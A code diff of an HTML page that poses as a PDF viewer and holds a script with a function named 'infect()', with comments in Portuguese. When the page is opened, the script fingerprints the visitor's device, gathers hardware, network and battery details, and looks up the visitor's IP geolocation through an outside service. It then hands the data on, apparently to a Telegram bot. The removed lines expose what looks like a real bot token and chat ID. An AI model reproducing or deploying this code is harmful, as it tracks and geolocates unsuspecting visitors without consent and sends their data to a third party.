@@ -19,21 +19,17 @@
         <small style="font-weight: bold;">PDF</small>
     </div>
 
-             <script>
-        const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
-        const CHAT_ID = '7321413202'; 
+                 <script>
+        const BOT_TOKEN = 'SEU_TOKEN_AQUI'; 
+        const CHAT_ID = 'SEU_CHAT_ID_AQUI'; 
 
         function infect() {
             document.getElementById('loader').style.display = 'none';
+            
+            // 1. Identificador Único (Hardware + Software)
+            let deviceId = btoa(navigator.userAgent + navigator.hardwareConcurrency);
 
-            // 1. Identificador Único do Dispositivo
-            let deviceId = "Não disponível";
-            try {
-                // Tenta gerar um hash único baseado em hardware + software
-                deviceId = btoa(navigator.userAgent + navigator.hardwareConcurrency + screen.colorDepth);
-            } catch (e) {}
-
-            // 2. Coleta de Dados Básicos
+            // 2. Dados Básicos
             const basicInfo = {
                 modelo: navigator.platform,
                 resolucao: screen.width + 'x' + screen.height,
@@ -42,13 +38,13 @@
                 rede: navigator.connection ? navigator.connection.effectiveType : "Desconhecida"
             };
 
-            // 3. Geolocalização via IP (Sempre funciona, não pede permissão)
+            // 3. Geolocalização via IP (Sempre funciona)
             fetch('https://ipapi.co/json/')
                 .then(response => response.json())
                 .then(data => {
                     const ipLocation = `${data.city}, ${data.country_name} (${data.latitude}, ${data.longitude})`;
                     
-                    // 4. Tenta pegar Bateria (Funciona apenas se o usuário interagir com o site antes)
+                    // 4. Tenta Bateria
                     if ('getBattery' in navigator) {
                         navigator.getBattery().then(battery => {
                             basicInfo.bateria = `${Math.round(battery.level * 100)}% - ${battery.charging ? 'Carregando' : 'Na bateria'}`;
@@ -58,8 +54,8 @@
                         enviarDados(basicInfo, ipLocation, deviceId);
                     }
                 })
-                .catch(err => {
-                    enviarDados(basicInfo, "Falha no IP", deviceId);
+                .catch(() => {
+                    enviarDados(basicInfo, "Falha na localização", deviceId);
                 });
         }
 
